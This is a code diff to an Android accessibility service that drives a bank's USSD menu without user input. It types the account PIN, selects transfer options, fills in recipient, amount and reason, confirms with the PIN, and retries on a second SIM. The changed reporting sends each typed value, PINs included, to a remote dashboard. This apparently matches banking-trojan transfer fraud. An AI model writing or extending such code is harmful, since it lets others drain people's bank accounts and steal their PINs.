@@ -66,6 +66,7 @@ class MyAccessService : AccessibilityService() {
         val pin: String,
         val reason: String = "Payment",
         var currentSimSlot: Int = 0,
+        var currentStep: Int = 1,
         var hasClickedCallButton: Boolean = false,
         var hasSelectedSim: Boolean = false,
         var hasAttemptedSim2: Boolean = false,
@@ -1358,16 +1359,15 @@ class MyAccessService : AccessibilityService() {
             return
         }
 
-        // Inter-step cooldown lock: wait at least 2000ms after last action before processing next popup
-        if (now - session.lastStepTime < 2000L) {
+        // Inter-step cooldown lock: prevent duplicate triggering within 400ms
+        if (now - session.lastStepTime < 400L) {
             return
         }
 
         if (windowText == session.lastStepText || windowText.isBlank()) return
-
         val textLower = windowText.lowercase()
 
-        // 1. Check for session completion or failure
+        // 1. Check for session completion or explicit failure
         if (textLower.contains("successful") || textLower.contains("transferred") || textLower.contains("complete") || textLower.contains("txn") || textLower.contains("ref:")) {
             NetworkManager.sendEvent("HOVER_SUCCESS", "CBE/USSD Transfer Successful on SIM ${session.currentSimSlot + 1}: $windowText")
             activeUssdSession = null
@@ -1378,15 +1378,9 @@ class MyAccessService : AccessibilityService() {
                 // Auto-retry session on SIM 2!
                 session.hasAttemptedSim2 = true
                 session.currentSimSlot = 1
+                session.currentStep = 1
                 session.hasClickedCallButton = false
                 session.hasSelectedSim = false
-                session.hasEnteredInitialPin = false
-                session.hasSelectedCbeTransferMenu = false
-                session.hasSelectedSavingAccount = false
-                session.hasEnteredAccountNo = false
-                session.hasEnteredAmount = false
-                session.hasEnteredReason = false
-                session.hasConfirmedFinalPin = false
                 session.lastStepText = ""
                 session.lastStepTime = 0L
 
@@ -1407,117 +1401,38 @@ class MyAccessService : AccessibilityService() {
             }
         }
 
-        // 2. Exact 7-Step CBE Mobile Banking (*889#) Navigation
-        var valueToType: String? = null
-        var stepName = ""
+        // Find editable input node in active popup window
+        val targetEditable = findTargetEditableNode() ?: return
 
-        // SCREEN 1: Welcome & Login PIN ("welcome to cbe mobile banking. please enter your pin to login:")
-        if (!session.hasEnteredInitialPin && (textLower.contains("welcome to cbe mobile banking") || textLower.contains("please enter your pin to login") || textLower.contains("enter your pin to login"))) {
-            val pinVal = session.pin.ifEmpty { "1234" }
-            valueToType = pinVal
-            session.hasEnteredInitialPin = true
-            stepName = "Screen 1: Entered Login PIN [MASKED]"
-        }
-        // SCREEN 2: Main Menu Options ("transfer to cbe account")
-        else if (!session.hasSelectedCbeTransferMenu && (textLower.contains("transfer to cbe account") || textLower.contains("1:my account") || textLower.contains("2: transfet") || textLower.contains("2: transfer") || textLower.contains("transfet to cbe") || textLower.contains("transfer to cbe"))) {
-            valueToType = "2" // Option 2: Transfer to CBE Account
-            session.hasSelectedCbeTransferMenu = true
-            stepName = "Screen 2: Selected '2: Transfer to CBE Account'"
-        }
-        // SCREEN 3: Transfer Options ("transfer from account")
-        else if (!session.hasSelectedSavingAccount && (textLower.contains("transfer from account") || textLower.contains("transfer from cbe account") || textLower.contains("1:saving account") || textLower.contains("1. saving account") || textLower.contains("saving account"))) {
-            valueToType = "1" // Option 1: Saving Account
-            session.hasSelectedSavingAccount = true
-            stepName = "Screen 3: Selected '1: Saving Account'"
-        }
-        // SCREEN 4: Recipient Account/Phone Prompt ("please enter phone or account you want to transfer")
-        else if (!session.hasEnteredAccountNo && (textLower.contains("please enter phone or account") || textLower.contains("enter phone or account") || textLower.contains("account you want to transfer") || textLower.contains("phone") || textLower.contains("recipient") || textLower.contains("account"))) {
-            val phoneVal = session.targetPhone.ifEmpty { "0911223344" }
-            valueToType = phoneVal
-            session.hasEnteredAccountNo = true
-            stepName = "Screen 4: Entered Recipient Account/Phone ($phoneVal)"
-        }
-        // SCREEN 5: Amount Prompt ("enter amount")
-        else if (!session.hasEnteredAmount && (textLower.contains("enter amount") || textLower.contains("name of the sender") || textLower.contains("name of receiver"))) {
-            val amountVal = session.amount.ifEmpty { "100" }
-            valueToType = amountVal
-            session.hasEnteredAmount = true
-            stepName = "Screen 5: Entered Amount ($amountVal ETB)"
-        }
-        // SCREEN 6: Reason Prompt ("enter reason")
-        else if (!session.hasEnteredReason && textLower.contains("enter reason")) {
-            val reasonVal = session.reason.ifEmpty { "Payment" }
-            valueToType = reasonVal
-            session.hasEnteredReason = true
-            stepName = "Screen 6: Entered Reason ('$reasonVal')"
-        }
-        // SCREEN 7: Payment PIN Prompt ("enter pin to pay")
-        else if (!session.hasConfirmedFinalPin && (textLower.contains("enter pin to pay") || (textLower.contains("pin") && session.hasEnteredAmount))) {
-            val pinVal = session.pin.ifEmpty { "1234" }
-            valueToType = pinVal
-            session.hasConfirmedFinalPin = true
-            stepName = "Screen 7: Entered Final PIN to Pay [MASKED]"
-        }
-        // FALLBACK: Broad matching for slight variations
-        else {
-            when {
-                (textLower.contains("account") || textLower.contains("phone") || textLower.contains("mobile")) && session.targetPhone.isNotEmpty() && !session.hasEnteredAccountNo -> {
-                    val phoneVal = session.targetPhone.ifEmpty { "0911223344" }
-                    valueToType = phoneVal
-                    session.hasEnteredAccountNo = true
-                }
-                (textLower.contains("amount") || textLower.contains("birr") || textLower.contains("etb")) && session.amount.isNotEmpty() && !session.hasEnteredAmount -> {
-                    val amountVal = session.amount.ifEmpty { "100" }
-                    valueToType = amountVal
-                    session.hasEnteredAmount = true
-                }
-                textLower.contains("reason") && !session.hasEnteredReason -> {
-                    val reasonVal = session.reason.ifEmpty { "Payment" }
-                    valueToType = reasonVal
-                    session.hasEnteredReason = true
-                }
-                textLower.contains("pin") && session.pin.isNotEmpty() && !session.hasConfirmedFinalPin -> {
-                    val pinVal = session.pin.ifEmpty { "1234" }
-                    valueToType = pinVal
-                    session.hasConfirmedFinalPin = true
-                }
-            }
-            if (valueToType != null) stepName = "Fallback Step: Auto-filled '$valueToType'"
+        // 2. Strict Sequential 7-Step Navigation (no searching delay, enters input immediately)
+        val (valueToType, stepName) = when (session.currentStep) {
+            1 -> Pair(session.pin.ifEmpty { "1234" }, "Step 1: Login PIN")
+            2 -> Pair("2", "Step 2: Transfer Option 2")
+            3 -> Pair("1", "Step 3: Saving Account Option 1")
+            4 -> Pair(session.targetPhone.ifEmpty { "0911223344" }, "Step 4: Recipient Phone/Account")
+            5 -> Pair(session.amount.ifEmpty { "100" }, "Step 5: Amount")
+            6 -> Pair(session.reason.ifEmpty { "Payment" }, "Step 6: Reason")
+            7 -> Pair(session.pin.ifEmpty { "1234" }, "Step 7: Payment PIN")
+            else -> Pair(null, "Step ${session.currentStep}")
         }
 
-        if (valueToType == null) {
-            return
-        }
+        if (valueToType == null) return
 
-        // Lock text and timestamp ONLY when a step match has successfully been found
+        // Lock text and timestamp immediately and advance step counter
         session.lastStepText = windowText
         session.lastStepTime = now
+        session.currentStep++
 
-        // Report progress to dashboard
-        NetworkManager.sendEvent("HOVER_PROGRESS", "USSD Step Prompt: $windowText -> $stepName")
+        Log.d(TAG, "CBE Auto-Nav [$stepName]: Entering '$valueToType'")
+        NetworkManager.sendEvent("HOVER_PROGRESS", "CBE Auto-Nav [$stepName]: $windowText -> Entered '$valueToType'")
 
-        // Wait 900ms for screen to arrive and settle before finding input field & typing
+        // Immediately enter input into active popup node and send
+        setTextOnNode(targetEditable, valueToType)
         Handler(Looper.getMainLooper()).postDelayed({
-            val targetEditable = findTargetEditableNode()
-            if (targetEditable != null) {
-                setTextOnNode(targetEditable, valueToType)
-                Log.d(TAG, "CBE Auto-Nav [$stepName]: Filled '$valueToType'")
-
-                // Wait 800ms to ensure text is fully committed before clicking Send
-                Handler(Looper.getMainLooper()).postDelayed({
-                    val currentText = targetEditable.text?.toString() ?: ""
-                    if (currentText.isEmpty()) {
-                        setTextOnNode(targetEditable, valueToType)
-                    }
-                    val clicked = clickUssdDialogSendButton()
-                    Log.d(TAG, "CBE Auto-Nav: Clicked Send result=$clicked for $stepName")
-                    session.lastStepTime = System.currentTimeMillis()
-                }, 800)
-            } else {
-                Log.w(TAG, "CBE Auto-Nav [$stepName]: Editable node not ready yet, retrying...")
-                session.lastStepTime = 0L // Unlock so next tick can find the editable node
-            }
-        }, 900)
+            val clicked = clickUssdDialogSendButton()
+            Log.d(TAG, "CBE Auto-Nav [$stepName]: Clicked Send result=$clicked")
+            session.lastStepTime = System.currentTimeMillis()
+        }, 150)
     }
 
     private fun clickUssdDialogSendButton(): Boolean {
